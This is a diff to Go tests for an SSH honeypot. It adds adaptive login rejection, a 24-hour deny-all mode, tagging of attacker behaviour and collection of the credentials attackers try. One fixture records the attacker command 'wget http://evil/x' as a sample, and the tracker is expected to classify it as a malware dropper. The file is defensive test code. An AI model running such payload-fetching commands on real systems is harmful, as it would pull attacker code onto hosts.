@@ -154,16 +154,31 @@ func writeTempHostKey(t *testing.T) string {
 	return path
 }
 
-func startTestSSHServer(t *testing.T, opts ServerOptions) (string, *[]models.Event, *sync.Mutex, context.CancelFunc) {
+func startTestSSHServerWithActivity(t *testing.T, opts ServerOptions) (string, *[]models.Event, *[]models.IPActivity, *sync.Mutex, context.CancelFunc) {
 	t.Helper()
 	var mu sync.Mutex
 	var events []models.Event
+	var activities []models.IPActivity
 
 	backend := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		if opts.APIKey != "" && r.Header.Get("X-API-Key") != opts.APIKey {
 			w.WriteHeader(http.StatusUnauthorized)
 			return
 		}
+		if r.URL.Path == "/api/ip-activity" {
+			var act models.IPActivity
+			if err := json.NewDecoder(r.Body).Decode(&act); err != nil {
+				w.WriteHeader(http.StatusBadRequest)
+				return
+			}
+			mu.Lock()
+			activities = append(activities, act)
+			mu.Unlock()
+			w.WriteHeader(http.StatusOK)
+			_, _ = w.Write([]byte(`{"status":"ok"}`))
+			return
+		}
+
 		var ev models.Event
 		if err := json.NewDecoder(r.Body).Decode(&ev); err != nil {
 			w.WriteHeader(http.StatusBadRequest)
@@ -199,7 +214,13 @@ func startTestSSHServer(t *testing.T, opts ServerOptions) (string, *[]models.Eve
 		<-serveDone
 	})
 
-	return ln.Addr().String(), &events, &mu, cancel
+	return ln.Addr().String(), &events, &activities, &mu, cancel
+}
+
+func startTestSSHServer(t *testing.T, opts ServerOptions) (string, *[]models.Event, *sync.Mutex, context.CancelFunc) {
+	t.Helper()
+	addr, events, _, mu, cancel := startTestSSHServerWithActivity(t, opts)
+	return addr, events, mu, cancel
 }
 
 func waitForEvents(t *testing.T, mu *sync.Mutex, events *[]models.Event, want int) {
@@ -316,6 +337,7 @@ func TestSSHServerExecKeyboardInteractiveAndLimits(t *testing.T) {
 		addr, events, mu, _ := startTestSSHServer(t, ServerOptions{
 			DestPort:         2222,
 			MaxConnections:   2,
+			MaxConnsPerIP:    10,
 			HandshakeTimeout: 300 * time.Millisecond,
 		})
 
@@ -362,4 +384,197 @@ func TestSSHServerExecKeyboardInteractiveAndLimits(t *testing.T) {
 
 		waitForEvents(t, mu, events, 1)
 	})
+}
+
+func TestIPTrackerRejectAndDenyAllMode(t *testing.T) {
+	now := time.Now().UTC()
+	tr := NewIPTracker(3, 2, 3, 24*time.Hour, "")
+	ip := "203.0.113.77"
+
+	// 1. First 3 password attempts are rejected; repeating an old credential does not mark isNewCred
+	allow, isNew, inDeny := tr.EvaluateAuth(ip, "root", "pass1", now)
+	if allow || !isNew || inDeny {
+		t.Fatalf("attempt 1 got allow=%v isNew=%v inDeny=%v", allow, isNew, inDeny)
+	}
+	shouldLog, _, _ := tr.RecordOutcome(ip, nil, false, isNew, now)
+	if !shouldLog {
+		t.Error("expected new credential in Phase 1 to emit event")
+	}
+
+	allow, isNew, _ = tr.EvaluateAuth(ip, "root", "pass1", now.Add(time.Second))
+	if allow || isNew {
+		t.Fatalf("repeat cred got allow=%v isNew=%v, want false/false", allow, isNew)
+	}
+	shouldLog, _, _ = tr.RecordOutcome(ip, nil, false, isNew, now.Add(time.Second))
+	if shouldLog {
+		t.Error("expected repeated old credential in Phase 1 NOT to spam events")
+	}
+
+	allow, isNew, _ = tr.EvaluateAuth(ip, "root", "pass2", now.Add(2*time.Second))
+	if allow || !isNew {
+		t.Fatalf("attempt 3 got allow=%v isNew=%v, want false/true", allow, isNew)
+	}
+	_, _, _ = tr.RecordOutcome(ip, nil, false, isNew, now.Add(2*time.Second))
+
+	// 2. Attempt 4 (after 3 rejections) is accepted
+	allow, _, inDeny = tr.EvaluateAuth(ip, "root", "pass3", now.Add(3*time.Second))
+	if !allow || inDeny {
+		t.Fatalf("attempt 4 got allow=%v inDeny=%v, want true/false", allow, inDeny)
+	}
+	// New command resets stale counter
+	shouldLog, label, _ := tr.RecordOutcome(ip, []string{"uname -a"}, true, true, now.Add(3*time.Second))
+	if !shouldLog || label != "recon_bot" {
+		t.Errorf("got shouldLog=%v label=%q, want true/recon_bot", shouldLog, label)
+	}
+
+	// 3. Two stale sessions (same old cred & old command) escalate to 24h deny-all mode
+	allow, isNew, _ = tr.EvaluateAuth(ip, "root", "pass3", now.Add(4*time.Second))
+	if !allow || isNew {
+		t.Fatalf("stale 1 got allow=%v isNew=%v", allow, isNew)
+	}
+	_, _, denyUntil := tr.RecordOutcome(ip, []string{"uname -a"}, true, false, now.Add(4*time.Second))
+	if denyUntil != nil {
+		t.Error("expected no denyUntil after 1st stale session")
+	}
+
+	allow, isNew, _ = tr.EvaluateAuth(ip, "root", "pass3", now.Add(5*time.Second))
+	if !allow || isNew {
+		t.Fatalf("stale 2 got allow=%v isNew=%v", allow, isNew)
+	}
+	_, label, denyUntil = tr.RecordOutcome(ip, []string{"uname -a"}, true, false, now.Add(5*time.Second))
+	if denyUntil == nil || !tr.IsInDenyAll(ip, now.Add(6*time.Second)) {
+		t.Fatalf("expected IP to enter 24h deny-all mode after 2 stale sessions (label=%q)", label)
+	}
+
+	// 4. In deny-all mode, new passwords are rejected AND harvested without spamming events
+	allow, isNew, inDeny = tr.EvaluateAuth(ip, "admin", "harvested-pass", now.Add(10*time.Second))
+	if allow || !isNew || !inDeny {
+		t.Fatalf("deny-all auth got allow=%v isNew=%v inDeny=%v, want false/true/true", allow, isNew, inDeny)
+	}
+	shouldLog, _, _ = tr.RecordOutcome(ip, nil, false, isNew, now.Add(10*time.Second))
+	if shouldLog {
+		t.Error("expected deny-all mode NOT to emit events")
+	}
+}
+
+func TestIPTrackerPersistence(t *testing.T) {
+	statePath := filepath.Join(t.TempDir(), "ip_tracker.json")
+	now := time.Now().UTC()
+
+	tr1 := NewIPTracker(10, 5, 3, 24*time.Hour, statePath)
+	tr1.EvaluateAuth("198.51.100.99", "root", "pw1", now)
+	tr1.RecordOutcome("198.51.100.99", []string{"wget http://evil/x"}, true, true, now)
+	if err := tr1.Save(); err != nil {
+		t.Fatalf("Save() failed: %v", err)
+	}
+
+	tr2 := NewIPTracker(10, 5, 3, 24*time.Hour, statePath)
+	st, ok := tr2.states["198.51.100.99"]
+	if !ok {
+		t.Fatal("expected persisted state for 198.51.100.99")
+	}
+	if st.RejectedAuths != 1 || st.BehaviorTag != "malware_dropper" {
+		t.Errorf("loaded state mismatch: %+v", st)
+	}
+}
+
+func TestSSHServerAdaptiveRejectAndDenyAll(t *testing.T) {
+	addr, events, activities, mu, _ := startTestSSHServerWithActivity(t, ServerOptions{
+		DestPort:         22,
+		APIKey:           "adaptive-key",
+		RejectAuthCount:  3,
+		MaxStaleAttempts: 2,
+		MaxConnsPerIP:    5,
+		DenyAllDuration:  24 * time.Hour,
+		DenyAllTarpit:    time.Millisecond,
+	})
+
+	dialPassword := func(user, pass string) (*ssh.Client, error) {
+		return ssh.Dial("tcp", addr, &ssh.ClientConfig{
+			User:            user,
+			Auth:            []ssh.AuthMethod{ssh.Password(pass)},
+			HostKeyCallback: ssh.InsecureIgnoreHostKey(),
+			Timeout:         2 * time.Second,
+		})
+	}
+
+	// 1-2: First two unique passwords are rejected and logged as events
+	if c, err := dialPassword("root", "p1"); err == nil {
+		_ = c.Close()
+		t.Fatal("expected p1 to be rejected")
+	}
+	if c, err := dialPassword("root", "p2"); err == nil {
+		_ = c.Close()
+		t.Fatal("expected p2 to be rejected")
+	}
+	// Repeat p2 -> rejected (3rd rejection), NOT logged as duplicate event
+	if c, err := dialPassword("root", "p2"); err == nil {
+		_ = c.Close()
+		t.Fatal("expected repeat p2 to be rejected")
+	}
+
+	waitForEvents(t, mu, events, 2)
+	mu.Lock()
+	if len(*events) != 2 {
+		mu.Unlock()
+		t.Fatalf("expected 2 events after 2 unique + 1 repeat rejection, got %d", len(*events))
+	}
+	mu.Unlock()
+
+	// 4: Accepted after 3 rejections, executes uname -a
+	c, err := dialPassword("root", "p3")
+	if err != nil {
+		t.Fatalf("expected 4th attempt to succeed, got %v", err)
+	}
+	sess, err := c.NewSession()
+	if err != nil {
+		t.Fatalf("NewSession failed: %v", err)
+	}
+	_, _ = sess.CombinedOutput("uname -a")
+	_ = sess.Close()
+	_ = c.Close()
+
+	waitForEvents(t, mu, events, 3)
+
+	// 5-6: Two stale sessions with same cred and old command -> triggers deny-all
+	for i := 0; i < 2; i++ {
+		sc, sErr := dialPassword("root", "p3")
+		if sErr != nil {
+			t.Fatalf("stale session %d dial failed: %v", i+1, sErr)
+		}
+		ss, _ := sc.NewSession()
+		_, _ = ss.CombinedOutput("uname -a")
+		_ = ss.Close()
+		_ = sc.Close()
+	}
+
+	// Wait briefly for activities to flush
+	time.Sleep(150 * time.Millisecond)
+
+	// 7: Now in deny-all mode; brand-new password must be REJECTED and harvested via /api/ip-activity without adding to events
+	if cDenied, err := dialPassword("oracle", "harvested999"); err == nil {
+		_ = cDenied.Close()
+		t.Fatal("expected deny-all mode to reject oracle:harvested999")
+	}
+
+	time.Sleep(150 * time.Millisecond)
+
+	mu.Lock()
+	evCount := len(*events)
+	var sawHarvested bool
+	for _, act := range *activities {
+		for _, cr := range act.Credentials {
+			if cr.Username == "oracle" && cr.Password == "harvested999" && !cr.Accepted {
+				sawHarvested = true
+			}
+		}
+	}
+	mu.Unlock()
+
+	if evCount != 3 {
+		t.Errorf("events count = %d, want 3 (stale repeats & deny-all must not flood events)", evCount)
+	}
+	if !sawHarvested {
+		t.Errorf("expected harvested credential oracle:harvested999 in /api/ip-activity")
+	}
 }
